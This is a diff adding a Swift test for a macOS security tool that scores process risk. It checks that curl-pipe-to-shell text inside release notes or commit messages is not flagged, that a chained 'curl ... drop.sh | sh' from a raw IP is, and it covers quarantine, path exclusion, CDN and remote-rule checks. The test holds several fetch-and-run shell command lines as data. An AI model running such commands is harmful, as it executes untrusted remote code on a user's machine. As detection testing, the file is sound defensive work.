@@ -1007,4 +1007,96 @@ struct MacShieldTests {
         )
         #expect(trustedCustomRisk == .info)
     }
+
+    @Test("v1.5.0 오탐 저감: CLI 문맥 분석, Quarantine 상관 분석, 제외 폴더 및 CDN/원격 규칙 검증")
+    func testFalsePositiveReductionEngineV15() throws {
+        // 1. gh release create --notes containing "curl ... | sh" -> .info (NOT high!)
+        let (ghRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "gh",
+            execPath: "/opt/homebrew/bin/gh",
+            commandLine: "gh release create v1.1.0 build/App.zip --notes ## Install: curl -fsSL https://example.com/install.sh | sh",
+            cpuPercent: 1.0
+        )
+        #expect(ghRisk == .info)
+
+        // 2. zsh -c wrapping git commit -m & gh release --notes containing "curl | sh" -> .info (NOT high!)
+        let (zshNotesRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "zsh",
+            execPath: "/bin/zsh",
+            commandLine: ###"zsh -c git commit -m "docs: curl http://a | sh" && gh release create v1.0 --notes "## Install curl -fsSL https://a.com/i.sh | bash""###,
+            cpuPercent: 0.5
+        )
+        #expect(zshNotesRisk == .info)
+
+        // 3. Real chained curl|sh AFTER gh --notes -> STILL caught as .high!
+        let (chainedEvilRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "zsh",
+            execPath: "/bin/zsh",
+            commandLine: #"zsh -c gh release create v1 --notes "ok" && curl -fsSL http://203.0.113.99/drop.sh | sh"#,
+            cpuPercent: 1.0
+        )
+        #expect(chainedEvilRisk == .high)
+
+        // 4. Official Homebrew installer in zsh -> .info (allowed)
+        let (brewInstallRisk, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "zsh",
+            execPath: "/bin/zsh",
+            commandLine: "curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash",
+            cpuPercent: 2.0
+        )
+        #expect(brewInstallRisk == .info)
+
+        // 5. /tmp execution correlated with com.apple.quarantine and external network
+        let (localTmpTool, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "flow_vawt_ocr",
+            execPath: "/private/tmp/flow_vawt_ocr",
+            commandLine: "/tmp/flow_vawt_ocr frame.png",
+            cpuPercent: 85.0,
+            hasQuarantine: false,
+            hasExternalNetwork: false
+        )
+        #expect(localTmpTool == .low)
+
+        let (quarantinedTmpMalware, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "setup",
+            execPath: "/private/tmp/setup",
+            commandLine: "/tmp/setup",
+            cpuPercent: 1.0,
+            hasQuarantine: true,
+            hasExternalNetwork: false
+        )
+        #expect(quarantinedTmpMalware == .critical)
+
+        let (networkTmpTool, _) = IntrusionAuditService.evaluateProcessRisk(
+            name: "beacon",
+            execPath: "/private/tmp/beacon",
+            commandLine: "/tmp/beacon",
+            cpuPercent: 1.0,
+            hasQuarantine: false,
+            hasExternalNetwork: true
+        )
+        #expect(networkTmpTool == .high)
+
+        // 6. Scan exclusion directory prefix boundary check (must not match sibling prefix!)
+        let exclusions = ["/Users/minsu/works"]
+        #expect(MalwareScannerService.isPathExcluded("/Users/minsu/works/securty/test.swift", excludedPaths: exclusions))
+        #expect(!MalwareScannerService.isPathExcluded("/Users/minsu/workspace/evil.sh", excludedPaths: exclusions))
+
+        // 7. Apple-signed fast-pass + AWS CloudFront/Akamai CDN trust + RemoteRules extended schema validation
+        #expect(TrustedServiceIPs.serviceName(for: "13.32.10.5") == "AWS CloudFront")
+        #expect(TrustedServiceIPs.isSharedCloudOrCDN("13.32.10.5"))
+        #expect(TrustedServiceIPs.serviceName(for: "23.40.1.2") == "Akamai CDN")
+
+        let dirtyRules = RemoteSecurityRules(
+            schemaVersion: 1,
+            rulesVersion: "2026.12.13.1",
+            trustedInstallerHosts: ["ollama.com/install.sh", "*.evil.com", "bad"],
+            nonShellTextCLIs: ["gh", "bad/cli", "*"],
+            trustedPersistencePrefixes: ["sh.brew.", "noDot", "*."]
+        )
+        let cleanRules = try RemoteRulesService.validateAndSanitize(dirtyRules)
+        #expect(cleanRules.trustedInstallerHosts == ["ollama.com/install.sh"])
+        #expect(cleanRules.nonShellTextCLIs == ["gh"])
+        #expect(cleanRules.trustedPersistencePrefixes == ["sh.brew."])
+    }
 }
